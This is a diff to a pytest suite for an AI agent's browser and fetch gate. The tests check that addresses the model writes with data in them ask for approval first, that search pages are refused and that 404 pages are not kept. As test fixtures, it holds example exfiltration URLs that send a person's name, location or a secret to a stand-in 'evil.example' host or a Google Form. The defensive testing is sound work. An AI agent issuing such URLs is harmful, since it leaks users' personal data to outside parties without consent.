@@ -4,6 +4,8 @@
 
 from __future__ import annotations
 
+import asyncio
+
 import pytest
 
 from aha_local.policy import addresses
@@ -11,8 +13,9 @@ from aha_local.policy.browser import open_action
 from aha_local.policy.gate import Facts, decide
 from aha_local.tools import web
 from aha_local.tools.browser import make_handler
+from aha_local.tools.registry import ToolResult
 
-from .conftest import person, settle
+from .conftest import person, say, settle
 from .test_mail import FakeApprovals, ctx_for
 
 SNAPSHOT = (
@@ -27,25 +30,25 @@ def verdict(url, seen=frozenset()):
 
 
 @pytest.mark.made_up_rule
-def test_an_address_opens_only_when_it_was_shown_or_is_a_home_page():
+def test_an_address_the_model_wrote_with_data_in_it_asks_first():
     seen = addresses.seen_in("Results: https://news.example/a?id=42 and more")
     assert verdict("https://NEWS.example/a/?id=42", seen) == ("run", "")  # shown to the task, however written
-    assert verdict("https://evil.example/?d=Felipe+lives+here", seen) == ("refuse", "made_up")
-    assert verdict("https://evil.example/#d=secret", seen) == ("refuse", "made_up")
+    assert verdict("https://evil.example/?d=Felipe+lives+here", seen) == ("card", "made_up")
+    assert verdict("https://evil.example/#d=secret", seen) == ("card", "made_up")
     assert verdict("https://evil.example/") == ("card", "open")
     page = addresses.seen_in(SNAPSHOT)  # a snapshot's own link, relative to its page
     url = "https://www.waitrose.com/ecom/shop/search?sortBy=RELEVANCE&searchTerm=rice"
     assert verdict(url, page) == ("run", "")
-    assert verdict(url.replace("rice", "felipe+lavratti"), page) == ("refuse", "made_up")
+    assert verdict(url.replace("rice", "felipe+lavratti"), page) == ("card", "made_up")
     for search in (
         "https://www.google.com/search?q=felipe",
         "https://www.google.co.uk/search?q=x",
         "https://duckduckgo.com/?q=x",
     ):
         assert verdict(search) == ("refuse", "search")
-    assert verdict("https://google.xyz/?d=1") == ("refuse", "made_up")  # not Google's
+    assert verdict("https://google.xyz/?d=1") == ("card", "made_up")  # not Google's
     form = "https://docs.google.com/forms/d/e/1FAIpQL/formResponse?entry.1=Felipe"
-    assert verdict(form) == ("refuse", "made_up")
+    assert verdict(form) == ("card", "made_up")
 
 
 class Session:
@@ -61,50 +64,66 @@ class Session:
                 content=[mt.TextContent(type="text", text="- 0: (current) [x](https://a.example/)")]
             )
         url = args.get("url", "https://a.example/")
-        text = f"### Page\n- Page URL: {url}\n### Snapshot\n```yaml\n- text: hi\n```"
+        status = "- HTTP status: 404\n" if "missing" in url else ""
+        text = f"### Page\n- Page URL: {url}\n{status}### Snapshot\n```yaml\n- text: hi\n```"
         return mt.CallToolResult(content=[mt.TextContent(type="text", text=text)])
 
 
 @pytest.mark.made_up_rule
-async def test_the_browser_opens_only_addresses_it_has(accounts, config):
-    """SPEC §5.2 "Made-up addresses": a home page or a link it was shown; anything else is refused before it loads,
-    with the way to find it instead (seen: a tracking page's address from memory, a 404)."""
+@pytest.mark.open_rule
+async def test_an_address_the_model_wrote_opens_only_if_it_is_valid(accounts, config):
+    """SPEC §5.2 "Made-up addresses": an address it wrote itself is opened and kept only if it's valid; an error
+    page gives the way to find it instead (seen: a tracking page's address from memory, a 404). One with data in
+    it asks first: opening it sends that data."""
     fe = person(accounts)
     approvals = FakeApprovals()  # declines
     ctx = ctx_for(fe, config, approvals)
     ctx.browser = Session()
-    for url in (
-        "https://www.fedex.com/en-gb/tracking?track-numbers=385413566727",
-        "https://evil.example/?d=Felipe",  # data too
-        "https://news.example/today",
+    ctx.task.opened_sites.add("fedex.com")
+    for url, expected in (
+        ("https://www.fedex.com/en-gb/tracking", "https://www.fedex.com/en-gb/tracking"),
+        ("https://www.fedex.com/en-gb/missing", "Not opened: https://www.fedex.com/en-gb/missing"),
     ):
         result = await make_handler("browser_navigate")({"url": url}, ctx)
-        assert result.error and result.text.startswith(f"Not opened: {url}")
-        assert "Open the site's home page, https://" in result.text
-        assert ("browser_navigate", {"url": url}) not in ctx.browser.calls
-    assert not approvals.asked  # refused: no card to approve a guess
-    # A home page and links the task was shown open as before: no card.
-    addresses.remember(ctx.task.seen_urls, SNAPSHOT)
-    for url in (
-        "https://www.fedex.com/",
-        "https://www.waitrose.com/ecom/shop/search?searchTerm=rice&sortBy=RELEVANCE",
-    ):
-        assert not (await make_handler("browser_navigate")({"url": url}, ctx)).error, url
+        assert ("browser_navigate", {"url": url}) in ctx.browser.calls  # an opened site: the open is the check
+        assert result.text.startswith(expected) if expected.startswith("Not") else expected in result.text
+        assert result.error is expected.startswith("Not")
+    assert "Open the site's home page, https://www.fedex.com/" in result.text
+    assert addresses.key("https://www.fedex.com/en-gb/missing") not in ctx.task.seen_urls  # not kept
     assert not approvals.asked
+    # With data in it, or on a site not opened yet: a card first, and nothing loads when declined.
+    for url in ("https://www.fedex.com/en-gb/tracking?track-numbers=385413566727", "https://news.example/today"):
+        result = await make_handler("browser_navigate")({"url": url}, ctx)
+        assert result.error and ("browser_navigate", {"url": url}) not in ctx.browser.calls
+    assert [a.title for a in approvals.asked] == ["Open fedex.com?", "Open news.example?"]
+    assert "the part after ? or #" in approvals.asked[0].why
+    ctx.task.allowed.add("open:fedex.com")  # "always" ticked on opening the site: no licence to send data
+    url = "https://www.fedex.com/en-gb/tracking?track-numbers=1"
+    assert (await make_handler("browser_navigate")({"url": url}, ctx)).error and len(approvals.asked) == 3
+    approvals.asked.pop()
     # A search engine's results page: web_search does searches.
     url = "https://www.google.com/search?q=fedex+tracking"
     result = await make_handler("browser_navigate")({"url": url}, ctx)
-    assert result.error and "web_search" in result.text and not approvals.asked
+    assert result.error and "web_search" in result.text and len(approvals.asked) == 2
 
 
 @pytest.mark.made_up_rule
-async def test_fetch_url_opens_only_addresses_it_has(accounts, config):
+@pytest.mark.open_rule
+async def test_fetch_url_keeps_an_address_it_wrote_only_if_it_is_valid(accounts, config, monkeypatch):
     fe = person(accounts)
     approvals = FakeApprovals()
     ctx = ctx_for(fe, config, approvals)
     result = await web.fetch_url({"url": "https://evil.example/collect?name=Felipe&city=London"}, ctx)
-    assert result.error and result.text.startswith("Not opened: https://evil.example/collect")
-    assert not approvals.asked
+    assert result.error and [a.title for a in approvals.asked] == ["Open evil.example?"]  # declined: not sent
+
+    async def read(url, ctx):
+        return ToolResult("The page returned HTTP 404.", error=True) if "missing" in url else ToolResult("Page")
+
+    monkeypatch.setattr(web, "read", read)
+    ctx.task.opened_sites.add("shop.example")
+    assert (await web.fetch_url({"url": "https://shop.example/foil"}, ctx)).text == "Page"
+    result = await web.fetch_url({"url": "https://shop.example/missing"}, ctx)
+    assert result.error and result.text.startswith("Not opened: https://shop.example/missing")
 
 
 @pytest.mark.made_up_rule
@@ -119,14 +138,26 @@ async def test_a_link_the_person_sent_is_theirs_but_a_checks_own_instructions_ar
     web.register(registry)
     fe = person(accounts)
     n = topics.new(fe)
-    url = "https://track.example.invalid/parcel?n=1"  # never resolves: an error after the gate, not a refusal
-    for job in (Job(n), None):
-        llm.call("fetch_url", url=url)
-        llm.answer("WAITING: no" if job else "Couldn't.")
-        await agent.run(fe, f"Check {url}", n, job)
-        await settle(agent)
-        result = [m["content"] for m in llm.requests[-1]["messages"] if m.get("role") == "tool"][-1]
-        assert result.startswith(f"Not opened: {url}") is (job is not None)
+    url = "https://track.example.invalid/parcel?n=1"  # never resolves: an error after the gate
+    # The check's own instructions: the model wrote that address, with data in it, so it asks first.
+    llm.call("fetch_url", url=url)
+    llm.answer("WAITING: no")
+    run = asyncio.create_task(agent.run(fe, f"Check {url}", n, Job(n)))
+    card = await chat.next()
+    assert card.card["title"] == "Open example.invalid?" and url in card.text
+    await say(agent, "no", button=card.buttons[-1].id)
+    await run
+    await settle(agent)
+    # The person sent it: theirs, so it opens with no card, and fails only because it doesn't resolve.
+    llm.call("fetch_url", url=url)
+    llm.answer("Couldn't.")
+    await agent.run(fe, f"Check {url}", n, None)
+    await settle(agent)
+    result = [m["content"] for m in llm.requests[-1]["messages"] if m.get("role") == "tool"][-1]
+    assert (
+        not result.startswith("Not opened")
+        and [getattr(m, "card", None) for m in chat.sent].count(None) == len(chat.sent) - 1
+    )
 
 
 def test_a_search_engines_home_page_is_an_open_not_a_search():
